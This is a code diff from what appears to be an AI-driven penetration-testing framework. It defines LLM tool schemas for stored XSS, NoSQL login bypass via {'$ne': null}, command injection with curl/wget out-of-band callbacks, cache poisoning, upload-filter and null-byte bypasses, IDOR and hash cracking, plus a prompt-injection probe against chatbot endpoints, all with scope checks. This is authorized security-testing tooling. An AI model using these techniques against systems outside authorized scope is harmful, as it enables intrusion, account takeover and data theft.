+                    "description": "Optional form field names; if omitted the page is fetched and its forms parsed"}},
+         "required": ["url"]}},
+    {"name": "run_stored_xss",
+     "description": ("INTRUSIVE: SECOND-ORDER / STORED XSS. Submits a unique executing canary into a form, then "
+                     "browser-loads display pages and confirms the payload EXECUTES somewhere it was not directly "
+                     "reflected (alert with a unique marker = proof). Persists a canary to the target — Full mode, "
+                     "authorized testing only. Confirmed by real browser execution, never reflection."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "Form action URL that stores user input"},
+         "fields": {"type": "array", "items": {"type": "string"}, "description": "Optional form field names"}},
+         "required": ["url"]}},
+    {"name": "run_jsonp",
+     "description": ("JSONP information-leak validator. Probes common callback params (callback/jsonp/cb/...) with a "
+                     "UNIQUE marker and confirms ONLY when the response wraps sensitive data in our exact callback as "
+                     "EXECUTABLE JavaScript that is usable cross-origin (javascript content-type, or sniffable with no "
+                     "X-Content-Type-Options: nosniff). A plain JSON echo or an empty wrapper is NOT confirmed."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "Endpoint to test for a JSONP callback that leaks data"}},
+         "required": ["url"]}},
+    {"name": "run_anomaly_scan",
+     "description": ("ACTIVE: anomaly hunting ('intuition' leads). Fetches a page and flags verbose errors / stack "
+                     "traces / internal-path disclosure / debug + version-leak headers as advisory 'dig here' LEADS "
+                     "(candidate, never confirmed). Great on error pages and app roots."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "Page/endpoint to inspect for anomalies"}}, "required": ["url"]}},
+    {"name": "run_param_mine",
+     "description": ("INTRUSIVE: active PARAMETER MINING — brute-force hidden query parameters on an endpoint so "
+                     "injection probes reach inputs the crawl never saw. A candidate that reflects its canary or "
+                     "changes the response vs a random-param baseline is a DISCOVERY (added to the surface; a "
+                     "candidate lead, not a vulnerability). Intensity widens the wordlist."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "Endpoint/page to mine for hidden parameters"},
+         "words": {"type": "array", "items": {"type": "string"}, "description": "Optional extra param names"}},
+         "required": ["url"]}},
+    {"name": "run_nosqli",
+     "description": ("INTRUSIVE: NoSQL (MongoDB-style) operator-injection test on a parameterized URL. Appends an "
+                     "operator suffix to the param NAME (id[$ne]=, id[$regex]=) and compares against a plain "
+                     "non-matching-value control — an operator response that broadens back to baseline-shaped output "
+                     "confirms the parameter reaches a NoSQL query unsanitised. Also checks for driver error "
+                     "signatures (MongoDB/Mongoose/CouchDB/Redis/Elasticsearch). Read-only payloads."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "URL with query parameters, e.g. https://t/item?id=1"},
+         "params": {"type": "array", "items": {"type": "string"}, "description": "Params to test (default: all in the URL)"}},
+         "required": ["url"]}},
+    {"name": "run_llm_probe",
+     "description": ("INTRUSIVE: LLM/chatbot prompt-injection probe (CWE-1427 / OWASP LLM01). Only fires against "
+                     "a URL that already looks like a chat/AI endpoint (path hints: chat, assistant, copilot, "
+                     "bot, llm, conversation) — never spams every endpoint. Sends a benign instruction-override "
+                     "probe asking the model to emit a unique marker; CONFIRMED only on exact marker compliance. "
+                     "A separate system-prompt-leak probe is heuristic-only and always reported as a lead."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "Chat/AI endpoint URL, e.g. https://t/api/chat"},
+         "field_candidates": {"type": "array", "items": {"type": "string"},
+                              "description": "Optional JSON body field names to try (default: message/prompt/query/text/input)"}},
+         "required": ["url"]}},
+    {"name": "run_cache_poison",
+     "description": ("INTRUSIVE: Web cache-poisoning / unkeyed-header test (X-Forwarded-Host/Scheme/Proto, "
+                     "X-Host, X-Original-URL, X-Rewrite-URL). Uses its own cache-buster query param so it never "
+                     "touches a real visitor's cached response. CONFIRMED only when a SUBSEQUENT unpoisoned "
+                     "request to the same URL still receives the injected canary — proof the cache stored and "
+                     "served poisoned content. Single-shot: stops at the first confirmed/reflected header, never "
+                     "repeats poisoning against the same endpoint."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "Page URL to test, e.g. https://t/"}},
+         "required": ["url"]}},
+    {"name": "run_upload_test",
+     "description": ("INTRUSIVE: File-upload extension-filter bypass test (CWE-434). Non-destructive — every "
+                     "payload is a small inert canary, never functional shell code. Sends a plainly-blocked "
+                     "control (.exe) first; if rejected (proving a filter exists), tries disguised-extension "
+                     "bypass filenames (double extension, case variation, semicolon) with an image magic-byte "
+                     "prefix. CONFIRMED only when the control was rejected AND a bypass variant was accepted."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "A page URL whose upload form will be discovered, or the form action URL"},
+         "field": {"type": "string", "description": "Optional file input field name (if omitted, discovered from the page)"},
+         "other_fields": {"type": "array", "items": {"type": "string"}, "description": "Optional other form field names"},
+         "action": {"type": "string", "description": "Optional explicit form action URL"}},
+         "required": ["url"]}},
+    {"name": "run_form_nosqli",
+     "description": ("INTRUSIVE: NoSQL auth-bypass on a login endpoint via the POST/JSON request BODY — the canonical "
+                     "MongoDB login bypass, replacing a credential value with an operator object like {\"$ne\": null} "
+                     "instead of a string. Baselines with a benign credential, injects operator objects into each "
+                     "credential field, confirms a real bypass (a session/JWT token or 401->200 flip). "
+                     "Non-destructive: only submits login attempts."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "Login endpoint, e.g. https://t/api/login"},
+         "fields": {"type": "array", "items": {"type": "string"},
+                    "description": "Body field names (default: email/username + password)"}},
+         "required": ["url"]}},
+    {"name": "run_cmdi",
+     "description": ("INTRUSIVE: OS command-injection test on a parameterized URL. Three baseline-confirmed oracles: "
+                     "computed-output (echo of an arithmetic product across ; | & backtick $() separators — an echoed "
+                     "payload cannot false-positive), time-based blind (sleep with a sleep-0 control), and OOB (curl/"
+                     "wget to the native collaborator when BBH_OOB_BASE is set). Non-destructive payloads only."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "URL with query parameters, e.g. https://t/ping?host=x"},
+         "params": {"type": "array", "items": {"type": "string"}, "description": "Params to test (default: all in the URL)"},
+         "delay": {"type": "integer", "default": 5, "description": "Seconds for the time-based sleep probe"}},
+         "required": ["url"]}},
+    {"name": "run_zap",
+     "description": ("INTRUSIVE: Full OWASP ZAP DAST pass on an in-scope URL — builds a ZAP context from the mission "
+                     "scope, seeds it with discovered in-scope URLs, runs the spider + AJAX spider (SPA-aware) + active "
+                     "scan in-scope-only, and imports ZAP alerts as findings. Requires the optional ZAP daemon "
+                     "(docker compose --profile zap up); skips cleanly if ZAP_ADDR is unset."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"},
+         "spider_seconds": {"type": "integer", "default": 180},
+         "scan_seconds": {"type": "integer", "default": 600},
+         "scan_policy": {"type": "string", "description": "Optional ZAP scan-policy name; empty uses ZAP's Default Policy"},
+         "oast_service": {"type": "string", "description": "Optional OAST service for out-of-band detection: BOAST or Interactsh (needs the ZAP oast add-on)"}},
+         "required": ["url"]}},
+    {"name": "run_dalfox",
+     "description": "INTRUSIVE: XSS scanning of a URL (requires dalfox; skips gracefully if unavailable).",
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_sqlmap",
+     "description": ("INTRUSIVE: SQL-injection confirmation on a URL (requires sqlmap; skips gracefully if "
+                     "unavailable). Confirmed hits carry parsed proof (parameter, techniques, payloads, DBMS). "
+                     "intensity scales depth: standard L1R1 / deep L3R2+all-techniques / insane L5R3+read-only enumeration."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"}, "data": {"type": "string", "default": ""},
+         "intensity": {"type": "string", "enum": ["standard", "deep", "insane"]}}, "required": ["url"]}},
+    {"name": "generate_playbook",
+     "description": ("PASSIVE: Run the rule-based test-guidance engine over everything discovered so far and return a "
+                     "per-surface test playbook (what/how/payloads/confidence/tools/cURL/WSTG refs). Advisory only — "
+                     "call this after recon to plan targeted manual testing. Does not contact the target."),
+     "input_schema": {"type": "object", "properties": {}, "required": []}},
+    {"name": "store_finding",
+     "description": ("Store a confirmed, reproducible vulnerability for the report. Only call with real evidence and "
+                     "exact reproduction steps. Do NOT store theoretical issues."),
+     "input_schema": {"type": "object", "properties": {
+         "title": {"type": "string"}, "severity": {"type": "string", "enum": ["critical", "high", "medium", "low", "informational"]},
+         "target": {"type": "string"}, "description": {"type": "string"},
+         "reproduction_steps": {"type": "array", "items": {"type": "string"}}, "impact": {"type": "string"},
+         "cvss_score": {"type": "number"}, "cvss_vector": {"type": "string"}, "cwe": {"type": "string"},
+         "evidence": {"type": "string"}},
+         "required": ["title", "severity", "target", "description", "reproduction_steps", "impact"]}},
+    # ── capability expansion (2026-07) ──
+    {"name": "run_dork_gen",
+     "description": ("PASSIVE: Generate operator-ready search-engine dork queries for an in-scope host "
+                     "(scoped with site:). Offline — builds query TEXT only, never scrapes a search engine. "
+                     "Results are advisory recon leads."),
+     "input_schema": {"type": "object", "properties": {"target": {"type": "string"}}, "required": ["target"]}},
+    {"name": "run_hash_id",
+     "description": ("PASSIVE: Offline identification of hash types for already-obtained tokens (e.g. hashes dumped "
+                     "via a confirmed SQLi). Heuristic by length/charset/prefix; returns hashcat/John modes. "
+                     "No network, no target contact."),
+     "input_schema": {"type": "object", "properties": {
+         "hashes": {"type": "array", "items": {"type": "string"}}}, "required": ["hashes"]}},
+    {"name": "run_sourcemap",
+     "description": ("ACTIVE: Discover and analyse JavaScript source maps (*.js.map) for an in-scope JS bundle. "
+                     "Reconstructs original source and mines hidden routes, API endpoints, feature flags, and secrets "
+                     "(secrets stay leads until verified). Scope-guarded fetch."),
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string", "description": "URL of a JS bundle"}},
+                      "required": ["url"]}},
+    {"name": "run_metadata",
+     "description": ("ACTIVE: Fetch an in-scope file (image/PDF/office) and extract embedded metadata (EXIF GPS, "
+                     "author, software, timestamps). Uses exiftool when present, else a native pure-python reader "
+                     "(graceful). Disclosed PII/location is a lead."),
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_hash_crack",
+     "description": ("INTRUSIVE (offline): Attempt an OFFLINE dictionary crack of a SUPPLIED hash against a local "
+                     "wordlist using hashcat or John (whichever is installed; skips gracefully if neither). This is "
+                     "offline analysis of a hash you already hold — it NEVER contacts a live authentication endpoint "
+                     "and NEVER brute-forces credentials over the network."),
+     "input_schema": {"type": "object", "properties": {
+         "hash": {"type": "string"}, "hash_type": {"type": "string", "description": "optional; auto-identified if omitted"},
+         "wordlist": {"type": "string", "description": "catalog id or absolute path; defaults to the common-passwords list"}},
+         "required": ["hash"]}},
+    {"name": "run_ferox",
+     "description": "INTRUSIVE: Recursive content discovery via feroxbuster (optional; skips gracefully if unavailable). Native content_discovery + ffuf remain the default.",
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"}, "wordlist": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_dirsearch",
+     "description": "INTRUSIVE: Content discovery via dirsearch (optional; skips gracefully if unavailable).",
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"}, "wordlist": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_gobuster",
+     "description": "INTRUSIVE: Directory brute-force via gobuster (optional; skips gracefully if unavailable).",
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"}, "wordlist": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_nosqlmap",
+     "description": "INTRUSIVE: NoSQL-injection testing via NoSQLMap (optional; skips gracefully if unavailable). Native run_nosqli remains the default.",
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_dir_harvest",
+     "description": ("INTRUSIVE: Find browsable file directories (ftp/uploads/backup/…) and harvest sensitive files "
+                     "(confidential docs, source/DB backups, keys). On a blocked backup file, attempts a poison "
+                     "null-byte extension bypass. Scope-guarded; confirmed only when content is genuinely sensitive."),
+     "input_schema": {"type": "object", "properties": {"base_url": {"type": "string"}}, "required": ["base_url"]}},
+    {"name": "http_read",
+     "description": ("ACTIVE investigative primitive: send ONE scope-guarded read-only request (GET/HEAD/OPTIONS) with "
+                     "custom headers (e.g. an Authorization token you obtained) and get the response back "
+                     "(status/headers/body, secret-redacted). Use this to TEST a hypothesis: read another object's data "
+                     "(IDOR/BOLA), check whether a forged token authenticates, or enumerate. Off-scope is refused."),
+     "input_schema": {"type": "object", "properties": {
+         "method": {"type": "string", "enum": ["GET", "HEAD", "OPTIONS"], "default": "GET"},
+         "url": {"type": "string"}, "headers": {"type": "object"},
+         "session": {"type": "string", "description": "name of a session from acquire_session (acts as that identity)"},
+         "follow": {"type": "boolean", "default": True}}, "required": ["url"]}},
+    {"name": "http_diff",
+     "description": ("ACTIVE oracle primitive: send TWO scope-guarded read requests and return a DETERMINISTIC "
+                     "differential (status match, length delta, body similarity, distinct_objects flag). This is how you "
+                     "CONFIRM without guessing — e.g. request your own object vs another user's object and check they are "
+                     "distinct 200s. Provide {a:{url,headers}, b:{url,headers}}."),
+     "input_schema": {"type": "object", "properties": {
+         "a": {"type": "object"}, "b": {"type": "object"}}, "required": ["a", "b"]}},
+    {"name": "http_request",
+     "description": ("INTRUSIVE investigative primitive: send ONE scope-guarded request with ANY method + body "
+                     "(state-changing). Rides the approval gate. Use to attempt a WRITE test (add to another user's "
+                     "basket, submit a forged-token action, violate a business rule). Confirm the effect with a follow-up "
+                     "http_read/http_diff — never claim success from this call alone."),
+     "input_schema": {"type": "object", "properties": {
+         "method": {"type": "string", "default": "POST"}, "url": {"type": "string"},
+         "headers": {"type": "object"}, "body": {},
+         "session": {"type": "string", "description": "optional named session from acquire_session (acts as that identity)"},
+         "follow": {"type": "boolean", "default": True}}, "required": ["method", "url"]}},
+    {"name": "confirm_idor",
+     "description": ("ACTIVE oracle for IDOR/BOLA. STRONG proof needs TWO identities: pass target_url plus "
+                     "owner_session and attacker_session (from acquire_session). It confirms ONLY when the attacker "
+                     "reads the SAME object the owner sees (that is real cross-user access). With one identity "
+                     "(owned_url + session) it can only emit a LEAD — it cannot prove ownership from two distinct 200s. "
+                     "Always prefer the two-identity form for a confirmed finding."),
+     "input_schema": {"type": "object", "properties": {
+         "target_url": {"type": "string", "description": "the object (owned by the victim) to test"},
+         "owner_session": {"type": "string"}, "attacker_session": {"type": "string"},
+         "owner_headers": {"type": "object"}, "attacker_headers": {"type": "object"},
+         "owned_url": {"type": "string", "description": "single-identity fallback (lead only)"},
+         "session": {"type": "string"}, "headers": {"type": "object"}},
+         "required": ["target_url"]}},
+    {"name": "confirm_create_object_idor",
+     "description": ("INTRUSIVE (bounded + self-cleaning): CONFIRM an IDOR/BOLA by definitive ownership — "
+                     "create a uniquely-owned object as the owner persona, then read (Full: also delete) it "
+                     "as the attacker persona. A cross-persona hit on the marked object is a confirmed "
+                     "access-control break. Needs two acquired sessions (owner + attacker)."),
+     "input_schema": {"type": "object", "properties": {
+         "base_url": {"type": "string"}, "owner": {"type": "string"}, "attacker": {"type": "string"},
+         "app": {"type": "string"}, "specs": {"type": "array", "items": {"type": "object"}}},
+         "required": ["base_url", "owner", "attacker"]}},
+    {"name": "enumerate_ids",
+     "description": ("INTRUSIVE: bounded object-id enumeration on a templated URL (contains {id}). Give a numeric "
+                     "start/end (hard-capped at 50) and optional session; returns which ids are distinct "
+                     "populated 200s vs a nonexistent-id baseline. Emits a lead — confirm ownership with confirm_idor."),
+     "input_schema": {"type": "object", "properties": {
+         "url_template": {"type": "string"}, "start": {"type": "integer", "default": 1},
+         "end": {"type": "integer"}, "headers": {"type": "object"},
+         "session": {"type": "string", "description": "name of a session from acquire_session"}}, "required": ["url_template"]}},
+    {"name": "acquire_session",
+     "description": ("ACTIVE: log in ONCE with a supplied credential (JSON API or form) and store the session under a "
+                     "role name for reuse — then pass session=\"<role>\" to http_read/http_diff/confirm_idor/"
+                     "enumerate_ids to act as that identity. Acquire two roles (e.g. victim + attacker) to test "
+                     "cross-user access. This is authorized single-credential authentication, hard-capped — it NEVER "
+                     "iterates a password list. The token is stored server-side and never shown."),
+     "input_schema": {"type": "object", "properties": {
+         "login_url": {"type": "string"}, "username": {"type": "string"}, "email": {"type": "string"},
+         "password": {"type": "string"}, "role": {"type": "string", "default": "default"}},
+         "required": ["login_url", "password"]}},
+    {"name": "browser_navigate",
+     "description": ("ACTIVE: drive a real headless browser through a DECLARATIVE step list and capture the client-side "
+                     "state a DevTools session would show. Use for authenticated single-page-app flows (log in via the "
+                     "UI, then act) and to inspect what pure HTTP can't: localStorage/sessionStorage (tokens, feature "
+                     "flags), the XHR/fetch API calls the app makes (seeds the surface), loaded scripts, and DOM text. "
+                     "steps is a list of {action: goto|click|fill|press|wait, url?, selector?, value?, key?, ms?}. No "
+                     "arbitrary JavaScript. Every navigation is scope-checked; secret storage values are redacted."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "starting URL"},
+         "steps": {"type": "array", "items": {"type": "object", "properties": {
+             "action": {"type": "string", "enum": ["goto", "click", "fill", "press", "wait"]},
+             "url": {"type": "string"}, "selector": {"type": "string"},
+             "value": {"type": "string"}, "key": {"type": "string"}, "ms": {"type": "integer"}}}},
+         "session": {"type": "string", "description": "optional named session from acquire_session"},
+         "promote_session": {"type": "string", "description": "after the flow, save the browser's auth (JWT/cookie) as this named session"}},
+         "required": ["url"]}},
+    {"name": "test_numeric_abuse",
+     "description": ("INTRUSIVE business-logic probe: send a numeric field (quantity/price/amount/limit) a benign "
+                     "control plus out-of-range values (negative/zero/huge/fractional) to a state-changing request and "
+                     "report which the server ACCEPTS but should reject. Never finalizes a payment or irreversible "
+                     "action. Emits a lead — verify the downstream effect (e.g. a negative total) with http_read."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"}, "method": {"type": "string", "default": "POST"},
+         "param": {"type": "string", "description": "numeric field name; dot-path for nested (e.g. data.quantity)"},
+         "body": {"type": "object"}, "control": {}, "values": {"type": "array"},
+         "session": {"type": "string"}, "headers": {"type": "object"}}, "required": ["url", "param"]}},
+    {"name": "mission_state",
+     "description": ("PASSIVE: read the current investigation state — acquired identities, confirmed CAPABILITIES "
+                     "(database_read, foreign_object_read, admin_session, password_hash_obtained, …), objects seen, "
+                     "extracted variables, and chaining hints. Use it to plan the next step and chain capabilities."),
+     "input_schema": {"type": "object", "properties": {}, "required": []}},
+    {"name": "mission_intel",
+     "description": ("PASSIVE: read the Target Intelligence harvested from the target's own surface so far — "
+                     "candidates it leaked (emails, usernames, object-ids, routes, external URLs, decoded blobs, "
+                     "hints). Consume these as FIXTURES (a user-id to enumerate, a hidden route to hit, a decoded "
+                     "hint) instead of guessing — the general OSINT/source-review loop. Secrets are redacted."),
+     "input_schema": {"type": "object", "properties": {}, "required": []}},
+    {"name": "run_workflow",
+     "description": ("INTRUSIVE: execute a declarative technique-pack workflow. workflow = {id, requires:[capability:X], "
+                     "inputs:{var:val}, steps:[{do:http_read|http_request|confirm_idor|enumerate_ids|acquire_session|"
+                     "browser_navigate|test_numeric_abuse, as:<session>, extract:{var:'$.json.path' | {regex:'..'} | "
+                     "{header:'..'}}, ...}], assert:{field:confirmed,equals:true}|{capability:X}, produces:[capability:X]}. "
+                     "Variables {var} substitute into later steps. Reusable across targets — values come from inputs, not "
+                     "hardcoding. Confirmed findings come from confirm_* steps."),
+     "input_schema": {"type": "object", "properties": {"workflow": {"type": "object"},
+         "pack": {"type": "string", "description": "id of a built-in pack (see list_workflows)"},
+         "inputs": {"type": "object", "description": "input values for the pack"}}}},
+    {"name": "list_workflows",
+     "description": ("PASSIVE: list the built-in reusable technique packs (idor_read, bfla_privileged_action, "
+                     "price_quantity_tamper, object_id_sweep, …) and the inputs each needs. Run one with "
+                     "run_workflow{pack, inputs}."),
+     "input_schema": {"type": "object", "properties": {}, "required": []}},
+    {"name": "benchmark_lab",
+     "description": ("ACTIVE (lab benchmark only): score coverage against a known lab's completion oracle "
+                     "(juiceshop/dvwa), auto-detecting the lab from the page. Separate from detection — measurement "
+                     "only, never hardcoded into scanners."),
+     "input_schema": {"type": "object", "properties": {
+         "base_url": {"type": "string"}, "lab": {"type": "string"}}, "required": ["base_url"]}},
+]
+
+
+def _valid_jwt(tok: str) -> bool:
+    """True if tok is a structurally-valid, decodable JWT (eyJ header.payload.sig with a non-empty
+    JSON payload) — so a browser login promotes a REAL token, not any random storage value."""
+    import base64
+    parts = (tok or "").split(".")
+    if len(parts) != 3 or not tok.startswith("eyJ"):
+        return False
+    try:
+        pad = parts[1] + "=" * (-len(parts[1]) % 4)
+        payload = json.loads(base64.urlsafe_b64decode(pad.encode()).decode("utf-8", "replace"))
+        return isinstance(payload, dict) and bool(payload)
+    except Exception:
+        return False
+
+
+def _pick_session_token(storage_values, xhr_auth):
+    """Pick the best auth token for a browser-promoted session: a Bearer token OBSERVED on a real
+    XHR/fetch wins (it is what the app actually sends), else a structurally-valid JWT from web
+    storage. Returns None if neither yields a valid token (CHAD review #4 — not just first-JWT)."""
+    for a in (xhr_auth or []):
+        t = a[7:].strip() if str(a).lower().startswith("bearer ") else str(a).strip()
+        if _valid_jwt(t):
+            return t
+    for v in (storage_values or []):
+        if _valid_jwt(str(v)):
+            return str(v)
+    return None
+
+
+class ToolRegistry:
+    def __init__(self, scope: ScopeEngine, mission_id: str = None, lab_mode: bool = False,
+                 session_headers: dict = None, intensity: str = "standard"):
+        self.scope = scope
+        self.mission_id = mission_id
+        self.lab_mode = lab_mode
+        # Intensity dial (orthogonal to mode's permission gate): how HARD each heavy
+        # tool hits an in-scope target. standard = today's light/fast flags (default,
+        # no regression); deep = thorough; insane = maximum coverage (hours OK).
+        # Truth-first is unchanged — heavier flags surface more candidates, but the
+        # confirmation logic is identical, so leads stay leads.
+        self.intensity = (intensity or "standard").lower()
+        # Authenticated scanning: headers (Cookie/Authorization) shared with every
+        # HTTP request the tools make, so scans reach the post-login surface.
+        self.session_headers = session_headers or {}
+        # Mission request budget — off by default (limit 0 = unlimited); set BBH_REQUEST_BUDGET to
+        # cap how many HTTP requests one mission may make, so a runaway scan can't hammer a target.
+        import budget as _budget
+        self.budget = _budget.MissionBudget(int(os.environ.get("BBH_REQUEST_BUDGET", "0") or 0))
+        # Named sessions acquired at runtime by the investigative loop (role -> auth
+        # headers). The raw token is stored here and injected server-side; it is NEVER
+        # returned to the model. _login_attempts caps acquire_session to preserve the
+        # never-brute-force-credentials guarantee.
+        self._sessions = {}
+        self._login_attempts = 0
+        # capability-based investigation state (identities, ownership, capabilities, vars)
+        import investigation as _inv
+        self.state = _inv.InvestigationState()
+        self._Capability = _inv.Capability
+        # Target-intelligence store: every scoped fetch harvests candidates (emails, users,
+        # object-ids, routes, external URLs, encoded blobs, hints) into here so exploitation
+        # techniques can consume them as run-time FIXTURES (fixture_source=harvest). Secrets
+        # are redacted when this is serialized for the model / report / disk.
+        import intel as _intel
+        self.intel = _intel.IntelStore()
+        self._intel_mod = _intel
+        # Traffic capture: a unified Burp/ZAP-style ledger of every request/response (HTTP + browser),
+        # persisted at finalize and exportable as HAR. Bounded + secret-redacted.
+        import capture as _capture
+        self.capture = _capture.CaptureStore()
+        # set by the agent so long ZAP polls can honor a user stop
+        self.stop_event = None
+        # Shared recon accumulator consumed by guidance + surface.
+        dom = ""
+        if scope.in_scope:
+            dom = scope.in_scope[0].value.lstrip("*.")
+        self.recon: dict = {
+            "target": dom, "domain": dom, "subdomains": [], "live_hosts": [],
+            "nuclei": [], "dir_bust": {}, "misc": [], "takeover_candidates": [],
+            "http": {}, "nmap": {"open_ports": []},
+        }
+        self.urls: list = []
+        # LIVE canonical asset/intelligence graph — grown as observations arrive (see _graph_add_url),
+        # so the planner reads a current world model instead of a graph rebuilt only at finalize.
+        import asset_graph as _asset_graph
+        self.graph = _asset_graph.AssetGraph(mission_id or "default")
+
+    # ── tool schema exposure ─────────────────────────────────────
+    def get_claude_tools(self) -> list:
+        return CLAUDE_TOOLS
+
+    def get_openai_tools(self) -> list:
+        return [{"type": "function", "function": {
+            "name": t["name"], "description": t["description"], "parameters": t["input_schema"]}}
+            for t in CLAUDE_TOOLS]
+
+    # ── dispatch with scope enforcement ──────────────────────────
+    async def execute(self, tool_name: str, tool_input: dict, session_id: str) -> ToolResult:
+        if tool_name == "store_finding":
+            return await self._store_finding(tool_input)
+        if tool_name == "generate_playbook":
+            return await self._generate_playbook(tool_input)
+
+        single = tool_input.get("domain") or tool_input.get("target") or tool_input.get("url") or tool_input.get("base_url")
+        if single:
+            check = single.split("FUZZ")[0] if "FUZZ" in single else single
+            allowed, reason = self.scope.validate(check)
+            if not allowed:
+                return ToolResult(tool_name, single, False, "", [], f"SCOPE BLOCK: {reason}")
+
+        if "targets" in tool_input:
+            filtered = [t for t in tool_input["targets"] if self.scope.validate(t)[0]]
+            if not filtered:
+                return ToolResult(tool_name, "", False, "", [], "SCOPE BLOCK: No in-scope targets in list")
+            tool_input = {**tool_input, "targets": filtered}
+
+        method = getattr(self, f"_{tool_name}", None)
+        if not method:
+            return ToolResult(tool_name, "", False, "", [], f"Unknown tool: {tool_name}")
+        return await method(tool_input)
+
+    # external security tools make many requests internally; charge them against the mission budget
+    # by a per-tool weight so the budget is MISSION-WIDE (not just Apolaki's own HTTP transport).
+    _TOOL_WEIGHT = {"nuclei": 100, "ffuf": 100, "sqlmap": 100, "katana": 50, "nmap": 50, "dalfox": 50,
+                    "dirb": 50, "subfinder": 30, "httpx": 30, "whatweb": 10, "nikto": 100, "wpscan": 100}
+
+    # ── helpers ──────────────────────────────────────────────────
+    async def _cmd(self, cmd: list, timeout: int = 180) -> tuple:
+        if not shutil.which(cmd[0]):
+            return "", f"__MISSING__{cmd[0]}"
+        weight = self._TOOL_WEIGHT.get(os.path.basename(str(cmd[0])), 25)
+        if not self.budget.charge(weight):
+            return "", (f"__BUDGET__ mission request budget exhausted "
+                        f"(external tool '{os.path.basename(str(cmd[0]))}' costs {weight})")
+        try:
+            proc = await asyncio.create_subprocess_exec(
+                *cmd, stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.PIPE)
+            out, err = await asyncio.wait_for(proc.communicate(), timeout=timeout)
+            return out.decode(errors="replace"), err.decode(errors="replace")
+        except asyncio.TimeoutError:
+            return "", "Command timed out"
+        except Exception as e:
+            return "", str(e)
+
+    # ── capability-expansion tools (2026-07) ─────────────────────
+    async def _run_dork_gen(self, inp: dict) -> ToolResult:
+        """PASSIVE, offline: build operator-ready search-dork queries. No network."""
+        import dorks
+        target = (inp.get("target") or "").strip()
+        d = dorks.generate(target)
+        if not d["groups"]:
+            return ToolResult("dork_gen", target, False, "No valid host for dork generation", [])
+        # advisory recon lead carrying the ready-to-run queries (never a confirmed finding)
+        lead = {"title": f"Passive search-operator (dork) queries for {d['target']}",
+                "severity": "info", "family": "recon", "confidence": "lead",
+                "target": d["target"], "tags": ["osint", "dork", "passive"],
+                "description": "Operator-ready search queries (scoped with site:). Paste manually; not auto-scraped.",
+                "evidence": dorks.as_markdown(target)}
+        return ToolResult("dork_gen", d["target"], True,
+                          f"{len(d['flat'])} dork queries generated (offline)", [lead])
+
+    async def _run_hash_id(self, inp: dict) -> ToolResult:
+        """PASSIVE, offline: identify hash types for already-obtained tokens."""
+        import hashid_tool as hid
+        hashes = [h for h in (inp.get("hashes") or []) if isinstance(h, str)][:50]
+        ided = [{"hash": (h[:12] + "…") if len(h) > 12 else h, "candidates": hid.identify(h)}
+                for h in hashes if hid.identify(h)]
+        if not ided:
+            return ToolResult("hash_id", "", True, "No recognizable hashes", [])
+        lines = [f"- `{r['hash']}` → " + ", ".join(c["name"] for c in r["candidates"][:3]) for r in ided]
+        lead = {"title": f"Hash identification ({len(ided)} token(s))", "severity": "info",
+                "family": "crypto", "confidence": "lead", "tags": ["hash", "offline"],
+                "description": "Offline hash-type identification of already-obtained tokens.",
+                "evidence": "\n".join(lines)}
+        return ToolResult("hash_id", "", True, f"{len(ided)} hash(es) identified", [lead])
+
+    async def _run_sourcemap(self, inp: dict) -> ToolResult:
+        """ACTIVE: fetch + analyse a JS bundle's source map for hidden routes/APIs/secrets."""
+        import httpx
+        import sourcemap_tool as sm
+        url = (inp.get("url") or "").strip()
+        if not self.scope.validate(url)[0]:
+            return ToolResult("sourcemap", url, False, "Off-scope", [])
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        findings, analysed = [], None
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, headers=headers, timeout=25) as c:
+            body = ""
+            if not url.endswith(".map"):
+                try:
+                    body = (await c.get(url)).text
+                except Exception:
+                    body = ""
+            for map_url in ([url] if url.endswith(".map") else sm.candidate_map_urls(url, body)):
+                if not self.scope.validate(map_url)[0]:
+                    continue
+                try:
+                    r = await c.get(map_url)
+                except Exception:
+                    continue
+                if r.status_code != 200:
+                    continue
+                parsed = sm.parse(r.text)
+                if not parsed["sources"] and not parsed["content"]:
+                    continue
+                analysed = sm.analyze(parsed)
+                # seed discovered endpoints into the surface (each re-validated by _add_urls)
+                base = re.match(r"(https?://[^/]+)", url)
+                if base and analysed["endpoints"]:
+                    self._add_urls([base.group(1) + e for e in analysed["endpoints"] if e.startswith("/")])
+                # secrets/routes/flags are LEADS (truth-first) until a human verifies them
+                ev = ("Source map: %s\nHidden sources: %d\nRoutes: %s\nFeature flags: %s\nEndpoints: %d"
+                      % (map_url, len(analysed["sources"]), ", ".join(analysed["routes"][:15]) or "-",
+                         ", ".join(analysed["feature_flags"][:10]) or "-", len(analysed["endpoints"])))
+                findings.append({"title": f"Source map exposed ({map_url.rsplit('/', 1)[-1]})",
+                                 "severity": "low", "family": "exposure", "confidence": "lead",
